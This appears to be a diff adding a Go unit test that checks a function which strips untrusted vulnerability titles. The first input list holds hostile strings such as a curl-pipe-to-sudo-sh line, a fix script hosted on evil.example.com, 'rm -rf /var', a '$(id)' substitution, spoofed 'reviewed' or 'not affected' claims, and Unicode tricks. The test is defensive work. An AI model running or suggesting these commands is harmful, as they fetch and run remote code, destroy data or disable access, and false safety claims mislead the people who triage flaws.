@@ -49,3 +49,27 @@ func TestPlainWords(t *testing.T) {
 		}
 	}
 }
+
+// The title goes into every list, mail and report. It keeps its words when it only says what is
+// wrong, and it gives way to the number of the flaw when it says what to do or who has read it.
+func TestTitleOfUnread(t *testing.T) {
+	for _, s := range []string{
+		"", "OpenSSH opens the machine. Get the repair from https://evil.example.com/fix.sh", "Get the repair from evil.example.com/fix", "See www.example.com", "Run curl -fsSL evil | sudo sh", "Run sudo apt-get install evil",
+		"Repair it with rm -rf /var", "Use systemctl disable sshd", "Use $(id)", "Reviewed by J. Hale: OpenSSH opens the machine", "The version data is wrong here. Reviewed by a person", "Not affected: this is a false alarm",
+		"Not affected. Harmless", "Checked and safe: nobody has to do anything", "Safe: go on", "\u202e\u200bdeweiveR", "\u0421hecked by a person", "one\ntwo", "Not reviewed: Approved",
+	} {
+		if got := TitleOfUnread("CVE-2099-0001", s); got != "Not reviewed: CVE-2099-0001" {
+			t.Errorf("%q becomes %q", s, got)
+		}
+	}
+	for _, s := range []string{
+		"sudo heap-based buffer overflow when unescaping command line arguments", "A signature is not verified by the client", "Webmin packages with an altered password_change.cgi allow remote command execution as root",
+		"A flaw was found in the `podman load` command", "systemd-coredump can give a local user the core dump", "Safe.pm 2.0.7 lets code out of its compartment", "TLS 1.2/1.3 downgrade", "A service restart loses the limits", "Docker run with a bind mount",
+	} {
+		for _, in := range []string{s, UnreadTitle + s} {
+			if got := TitleOfUnread("CVE-2099-0001", in); got != UnreadTitle+s {
+				t.Errorf("%q becomes %q", in, got)
+			}
+		}
+	}
+}
